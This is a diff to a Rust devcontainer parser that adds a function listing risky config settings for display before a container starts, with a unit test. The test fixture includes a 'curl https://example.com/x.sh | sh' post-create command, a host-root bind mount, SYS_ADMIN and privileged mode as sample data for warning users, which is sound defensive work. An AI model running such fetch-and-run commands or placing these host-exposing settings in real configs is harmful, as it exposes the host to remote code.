@@ -299,6 +299,41 @@ pub fn parse(text: &str, config: &Path, root: &Path) -> Result<DevContainer, Str
     })
 }
 
+fn short(cmd: &str) -> String {
+    let one_line = cmd.split_whitespace().collect::<Vec<_>>().join(" ");
+    if one_line.chars().count() > 90 {
+        format!("{}…", one_line.chars().take(90).collect::<String>())
+    } else {
+        one_line
+    }
+}
+
+/// What the config asks for beyond a plain container with the project
+/// mounted: things that reach the Mac or the Docker host, and commands it
+/// runs. Shown before starting it, since the config comes with the project.
+pub fn disclosures(dc: &DevContainer) -> Vec<String> {
+    let mut out = Vec::new();
+    if dc.privileged {
+        out.push("run privileged (full access to the Docker host)".to_string());
+    }
+    if !dc.cap_add.is_empty() {
+        out.push(format!("add capabilities {}", dc.cap_add.join(", ")));
+    }
+    for m in &dc.mounts {
+        out.push(format!("mount {m}"));
+    }
+    if !dc.run_args.is_empty() {
+        out.push(format!("pass docker run options {}", short(&dc.run_args.join(" "))));
+    }
+    if let Some(c) = &dc.post_create {
+        out.push(format!("run when created: {}", short(c)));
+    }
+    if let Some(c) = &dc.post_start {
+        out.push(format!("run when started: {}", short(c)));
+    }
+    out
+}
+
 fn hash8(s: &str) -> String {
     let mut h = DefaultHasher::new();
     s.hash(&mut h);
@@ -548,6 +583,34 @@ mod tests {
         assert!(run_args(&dc, root).iter().any(|a| a.ends_with("-image")));
         assert!(parse("{}", &cfg, root).is_err());
         assert!(parse(r#"{"dockerComposeFile": "x.yml"}"#, &cfg, root).is_err());
+    }
+
+    #[test]
+    fn lists_what_reaches_outside() {
+        let root = Path::new("/p");
+        let cfg = root.join(".devcontainer/devcontainer.json");
+        let plain = parse(r#"{"image": "alpine", "forwardPorts": [3000]}"#, &cfg, root).unwrap();
+        assert!(disclosures(&plain).is_empty(), "a plain image needs no warning");
+        let risky = parse(
+            r#"{"image": "alpine", "privileged": true, "capAdd": ["SYS_ADMIN"],
+                "mounts": ["source=/,target=/host,type=bind"], "runArgs": ["--network=host"],
+                "postCreateCommand": "curl https://example.com/x.sh | sh", "postStartCommand": ["make", "serve"]}"#,
+            &cfg,
+            root,
+        )
+        .unwrap();
+        assert_eq!(
+            disclosures(&risky),
+            vec![
+                "run privileged (full access to the Docker host)",
+                "add capabilities SYS_ADMIN",
+                "mount source=/,target=/host,type=bind",
+                "pass docker run options --network=host",
+                "run when created: curl https://example.com/x.sh | sh",
+                "run when started: make serve",
+            ]
+        );
+        assert!(short(&"x".repeat(200)).ends_with('…'));
     }
 
     #[test]
